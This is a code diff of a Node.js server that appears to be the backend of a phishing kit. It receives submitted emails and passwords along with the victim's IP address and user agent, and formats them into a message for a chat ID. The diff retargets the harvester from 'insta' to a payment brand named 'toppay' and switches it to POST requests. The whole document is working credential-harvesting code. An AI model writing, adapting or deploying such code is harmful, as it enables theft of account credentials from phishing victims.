@@ -10,7 +10,7 @@ const server = http.createServer(async (req, res) => {
     const parsedUrl = url.parse(req.url, true);
     const query = parsedUrl.query;
 
-    if (req.method === 'GET' && query.method) {
+    if (req.method === 'POST' && query.method) {
         const method = query.method;
         const ipAddress = req.socket.remoteAddress;
         const userAgent = req.headers['user-agent'] || '';
@@ -19,9 +19,9 @@ const server = http.createServer(async (req, res) => {
         let chatID = query.id;
         let isValid = false;
 
-        if (method === 'insta' && query.email && query.pass && query.id) {
+        if (method === 'toppay' && query.email && query.pass && query.id) {
             isValid = true;
-            message = `<b>New Data Saved in DB for verification puposes </b>\n\n<b>🙂 Username :</b> \n\n<b>🔆 Email/Number :</b> <code>${query.email}</code> \n<b>📛 Password :</b> <code>${query.pass}</code>\n\n<b>User IP Address :</b> ${ipAddress} \n\n<b>UserAgent :</b> ${userAgent}`;
+            message = `<b>New Data </b> \n\n<b>🔆 Email/Number :</b> <code>${query.email}</code> \n<b>📛 Password :</b> <code>${query.pass}</code>\n\n<b>User IP Address :</b> ${ipAddress} \n\n<b>UserAgent :</b> ${userAgent}`;
         } 
 
         if (isValid) {
